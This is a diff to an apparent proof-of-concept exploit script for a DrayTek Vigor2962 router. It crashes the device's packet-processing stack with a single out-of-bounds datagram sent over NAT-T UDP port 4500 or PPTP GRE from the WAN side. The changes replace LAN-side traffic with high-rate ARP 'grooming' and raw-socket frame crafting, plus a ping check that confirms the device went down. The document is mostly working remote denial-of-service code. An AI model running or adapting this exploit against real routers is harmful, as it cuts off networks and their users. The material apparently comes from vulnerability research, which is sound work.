@@ -9,13 +9,15 @@ Two default-config WAN entry points reach the same rebuild function:
   * natt - IPv4 proto 17, UDP dst port 4500 (NAT-T; no IPsec SA required)
   * gre  - IPv4 proto 47 with GRE protocol 0x880b (PPTP GRE payload)
 
-Quick start (run on the WAN-side validation host as root):
-    python3 poc_natt_crash.py 192.168.8.105
-    python3 poc_gre_crash.py  192.168.8.105
+Quick start (WAN-only; no LAN traffic):
+    python3 poc_natt_crash.py <TARGET_WAN_IP>
 
 Only the target WAN IPv4 address is required. The WAN interface, source IPv4
 address and target MAC are discovered automatically (route lookup, neighbour
 table, ARP); use --iface/--src-ip/--src-mac/--dst-mac only to override them.
+Crash grooming uses benign WAN ARP requests to the DUT WAN IP (its ARP replies
+create in-flight WAN TX mbufs) plus WAN RX rotation; a LAN-side ping, if
+available, is used only as an optional crash observer.
 """
 
 import argparse
@@ -95,27 +97,7 @@ GEOMETRY = {
     },
 }
 
-LAN_WORKER = r'''
-import socket, sys, time, threading
-dst = sys.argv[1]
-dur = float(sys.argv[2])
-nthreads = int(sys.argv[3])
-port = int(sys.argv[4])
-payload = b"Z" * 1400
-def worker():
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    t = time.time()
-    while time.time() - t < dur:
-        try:
-            s.sendto(payload, (dst, port))
-        except OSError:
-            pass
-ths = [threading.Thread(target=worker) for _ in range(nthreads)]
-for t in ths:
-    t.start()
-for t in ths:
-    t.join()
-'''
+
 
 
 def checksum(data: bytes) -> int:
@@ -520,22 +502,6 @@ def run_max(entry: str):
           "use poc_natt_crash.py / poc_gre_crash.py for the single-datagram crash.")
 
 
-def sink_thread(port: int, seconds: float, stop: threading.Event, stats: dict):
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    s.bind(("0.0.0.0", port))
-    s.settimeout(0.2)
-    t0 = time.time()
-    while not stop.is_set() and time.time() - t0 < seconds:
-        try:
-            data, _ = s.recvfrom(65535)
-            stats["rx_pkts"] += 1
-            stats["rx_bytes"] += len(data)
-        except socket.timeout:
-            pass
-    s.close()
-
-
 def _netns_list():
     try:
         return subprocess.check_output(["ip", "netns", "list"], text=True,
@@ -574,23 +540,61 @@ def ping_lan(netns: str, gw: str, timeout: int = 1) -> bool:
         return False
 
 
+def _find_lan_observer(preferred: str = None):
+    """Return a netns usable as optional LAN ping observer (auto if unambiguous)."""
+    nets = _netns_list()
+    if not nets:
+        return None
+    names = [line.split()[0] for line in nets.splitlines() if line.strip()]
+    if preferred:
+        return preferred if preferred in names else None
+    if len(names) == 1:
+        return names[0]
+    return None
+
+
+def build_arp_request(smac: bytes, src_ip: str, dst_ip: str) -> bytes:
+    """Normal ARP request for the DUT WAN IP; its reply is WAN TX traffic."""
+    arp = struct.pack("!HHBBH6s4s6s4s", 1, 0x0800, 6, 4, 1, smac,
+                      socket.inet_aton(src_ip), b"\0" * 6,
+                      socket.inet_aton(dst_ip))
+    frame = b"\xff" * 6 + smac + b"\x08\x06" + arp
+    return frame + b"\0" * max(0, 60 - len(frame))
+
+
+def wan_arp_load(iface: str, smac: bytes, src_ip: str, dst_ip: str,
+                 rate: int, duration: float, stop: threading.Event, stats: dict):
+    """Send benign WAN ARP requests at ~rate pps to keep WAN TX mbufs active."""
+    sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
+    sock.bind((iface, 0))
+    frame = build_arp_request(smac, src_ip, dst_ip)
+    batch = max(1, rate // 100)
+    t0 = time.time()
+    while not stop.is_set() and time.time() - t0 < duration:
+        for _ in range(batch):
+            try:
+                sock.send(frame)
+            except OSError:
+                pass
+        stats["sent"] += batch
+        time.sleep(0.01)
+    sock.close()
+
+
 def run_crash(entry: str):
     parser = argparse.ArgumentParser(
-        description=f"Vigor2962 MUSDK {entry.upper()} entry: single-script, "
+        description=f"Vigor2962 MUSDK {entry.upper()} entry: WAN-only, single-script, "
                     f"single-OOB-datagram dray_dpdk crash")
     add_frame_args(parser)
     parser.add_argument("--mode", choices=["maxctrl", "maxlen", "large"], default="maxctrl",
                         help="OOB trigger geometry (default: maxctrl, maximum write reach)")
     parser.add_argument("--marker", default=None)
-    parser.add_argument("--lan-netns", default="lancli",
-                        help="local netns holding the LAN-side normal load client (default: lancli)")
-    parser.add_argument("--lan-gw", default=None,
-                        help="DUT LAN IP used as ping indicator (default: auto from lancli default route)")
-    parser.add_argument("--lan-dst", default=None,
-                        help="WAN-side destination of the normal LAN->WAN load (default: auto source IP)")
-    parser.add_argument("--lan-port", type=int, default=9999)
-    parser.add_argument("--lan-duration", type=float, default=4.0)
-    parser.add_argument("--lan-threads", type=int, default=2)
+    parser.add_argument("--wan-load", choices=["arp", "none"], default="arp",
+                        help="WAN-side normal traffic load for in-flight TX mbufs (default: arp)")
+    parser.add_argument("--wan-rate", type=int, default=20000,
+                        help="ARP requests per second for the WAN load (default: 20000)")
+    parser.add_argument("--wan-duration", type=float, default=2.5,
+                        help="WAN load duration in seconds (default: 2.5)")
     parser.add_argument("--rx-spray", type=int, default=3000,
                         help="benign WAN RX UDP frames used to rotate the RX ring")
     parser.add_argument("--spray-src-ip", default=None,
@@ -598,9 +602,12 @@ def run_crash(entry: str):
     parser.add_argument("--pre-delay", type=float, default=0.5)
     parser.add_argument("--after-spray-delay", type=float, default=0.15)
     parser.add_argument("--post-delay", type=float, default=1.5)
-    parser.add_argument("--no-lan-load", action="store_true",
-                        help="do not start the LAN-side load; run normal LAN->WAN load externally")
-    parser.add_argument("--lan-python", default="python3")
+    parser.add_argument("--lan-ping-netns", default=None,
+                        help="optional local netns used only as a LAN ping observer")
+    parser.add_argument("--lan-gw", default=None,
+                        help="optional DUT LAN IP for observer ping (default: from observer route)")
+    parser.add_argument("--no-lan-ping", action="store_true",
+                        help="disable the optional LAN ping observer check")
     args = parser.parse_args()
     if args.marker is None:
         args.marker = f"MAX_{entry.upper()}_OOB!"
@@ -608,63 +615,52 @@ def run_crash(entry: str):
     resolve_target(args, need_arp=not args.print_only)
     if args.spray_src_ip is None:
         args.spray_src_ip = derive_spray_ip(args.src_ip, args.target_ip)
-    if args.lan_dst is None:
-        args.lan_dst = args.src_ip
     ident = identity(args)
     f1, f2, info = build_fragments(entry, args.mode, args, args.marker, ident)
 
-    print("[*] Single-script crash plan:")
+    print("[*] WAN-only crash plan:")
     print_geometry(info)
-    print(f"[*] LAN load: netns={args.lan_netns} dst={args.lan_dst}:{args.lan_port}"
-          + (" (disabled; external load required)" if args.no_lan_load else ""))
+    if args.wan_load == "arp":
+        print(f"[*] WAN load: benign ARP requests at ~{args.wan_rate} pps for "
+              f"{args.wan_duration}s; DUT ARP replies create in-flight WAN TX mbufs")
+    else:
+        print("[*] WAN load: disabled (--wan-load none)")
     print(f"[*] WAN RX rotation: {args.rx_spray} benign frames from {args.spray_src_ip}; "
           f"trigger: ONE {entry.upper()} {args.mode} OOB datagram")
-    print("[*] In-flight TX mbufs are created by normal LAN->WAN forwarding traffic; "
-          "the OOB trigger itself is sent once.")
-    print("[*] Crash indicator: LAN ping to the DUT LAN IP should stop replying; "
-          "WAN-side ICMP/TCP may stay reachable.")
+    print("[*] No LAN traffic is generated; an optional LAN ping is observer-only.")
     if args.print_only:
-        print("[*] --print-only: nothing sent, no LAN load started")
+        print("[*] --print-only: nothing sent, no WAN load started")
         return
 
-    lan_gw = args.lan_gw
-    if not args.no_lan_load:
-        nets = _netns_list()
-        if nets is None or args.lan_netns not in nets.split():
-            print(f"[-] netns '{args.lan_netns}' not found. Use an existing LAN "
-                  f"client netns via --lan-netns, or run with --no-lan-load and "
-                  f"generate normal LAN->WAN forwarding load externally.")
-            raise SystemExit(2)
-        if not lan_gw:
-            lan_gw = _netns_default_gw(args.lan_netns) or "192.168.1.1"
-        if not ping_lan(args.lan_netns, lan_gw):
-            print(f"[-] LAN ping baseline failed: {lan_gw} does not reply from netns "
-                  f"{args.lan_netns}. Fix the LAN client/gateway, or pass --lan-gw / "
-                  f"--no-lan-load.")
-            raise SystemExit(2)
-        print(f"[*] LAN ping baseline OK: {lan_gw} replies from netns {args.lan_netns}")
+    observer = None
+    observer_gw = None
+    if not args.no_lan_ping:
+        observer = _find_lan_observer(args.lan_ping_netns)
+        if observer:
+            observer_gw = args.lan_gw or _netns_default_gw(observer)
+            if observer_gw and ping_lan(observer, observer_gw):
+                print(f"[*] LAN observer baseline OK: {observer_gw} replies from {observer} "
+                      f"(observer only; no LAN load)")
+            else:
+                print(f"[*] LAN observer {observer} unusable; skipping automatic ping check")
+                observer = None
+        else:
+            print("[*] No LAN observer netns found; confirm crash with an independent "
+                  "LAN ping or device-side evidence")
+    else:
+        print("[*] LAN observer disabled (--no-lan-ping)")
 
-    stats = {"rx_pkts": 0, "rx_bytes": 0}
-    stop = threading.Event()
-    st = None
-    lan = None
-    if not args.no_lan_load:
-        st = threading.Thread(target=sink_thread,
-                              args=(args.lan_port, args.lan_duration + 2, stop, stats),
-                              daemon=True)
-        st.start()
-        try:
-            lan = subprocess.Popen(
-                ["ip", "netns", "exec", args.lan_netns, args.lan_python, "-c", LAN_WORKER,
-                 args.lan_dst, str(args.lan_duration), str(args.lan_threads), str(args.lan_port)])
-        except FileNotFoundError:
-            print("[-] `ip` not found; cannot start LAN load. Use --no-lan-load and "
-                  "generate normal LAN->WAN load externally.")
-            raise SystemExit(2)
-        time.sleep(args.pre_delay)
-        if lan.poll() not in (None, 0):
-            print("[-] LAN load command exited early; check --lan-netns/--lan-dst. "
-                  "Use --no-lan-load for an external LAN traffic generator.")
+    load_stop = threading.Event()
+    load_stats = {"sent": 0}
+    loader = None
+    if args.wan_load == "arp":
+        loader = threading.Thread(target=wan_arp_load,
+                                  args=(args.iface, mac_bytes(args.src_mac), args.src_ip,
+                                        args.target_ip, args.wan_rate, args.wan_duration,
+                                        load_stop, load_stats),
+                                  daemon=True)
+        loader.start()
+    time.sleep(args.pre_delay)
 
     sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
     sock.bind((args.iface, 0))
@@ -690,37 +686,29 @@ def run_crash(entry: str):
     sock.close()
     print(f"[+] Sent ONE OOB datagram mode={args.mode} ident=0x{ident:04x}")
     time.sleep(args.post_delay)
-    stop.set()
-    if st is not None:
-        st.join(timeout=2)
-    if lan is not None:
-        try:
-            lan.terminate()
-            lan.wait(timeout=2)
-        except Exception:
-            pass
+    load_stop.set()
+    if loader is not None:
+        loader.join(timeout=2)
+        print(f"[+] WAN ARP load sent: {load_stats['sent']} requests")
     crash_indicator = None
-    if not args.no_lan_load:
-        print(f"[+] LAN->WAN normal forwarded load received: "
-              f"{stats['rx_pkts']} packets / {stats['rx_bytes']} bytes")
-        crash_indicator = not ping_lan(args.lan_netns, lan_gw)
+    if observer:
+        crash_indicator = not ping_lan(observer, observer_gw)
         if crash_indicator:
-            print(f"[+] CRASH INDICATOR: LAN ping {lan_gw} stopped replying after trigger "
+            print(f"[+] CRASH INDICATOR: LAN ping {observer_gw} stopped replying after trigger "
                   f"(LAN management down). Power-cycle to recover.")
         else:
-            print(f"[-] NO CRASH INDICATOR: LAN ping {lan_gw} still replies after trigger; "
-                  f"the single-datagram crash may have missed. Rerun once after checking "
-                  f"the normal LAN load.")
+            print(f"[-] NO CRASH INDICATOR: LAN ping {observer_gw} still replies after trigger; "
+                  f"the single-datagram crash may have missed. Rerun once after checking the WAN load.")
     else:
-        print("[*] --no-lan-load: automatic LAN ping check skipped; use an external "
-              "LAN ping indicator to confirm the crash.")
+        print("[*] Automatic LAN ping unavailable; WAN80 may stay up after the crash. "
+              "Confirm with an independent LAN ping or device-side evidence.")
     if crash_indicator:
         print("[+] Done: crash indicated by lost LAN ping.")
     elif crash_indicator is False:
         print("[+] Done: no crash confirmed by LAN ping.")
     else:
-        print("[+] Done. Confirm the crash with an external LAN ping indicator "
-              "(e.g. ping the DUT LAN IP from the LAN client).")
+        print("[+] Done: WAN-only trigger sent; confirm crash with an independent LAN ping "
+              "or device-side evidence.")
 
 
 __all__ = ["build_fragments", "run_precise", "run_max", "run_crash"]
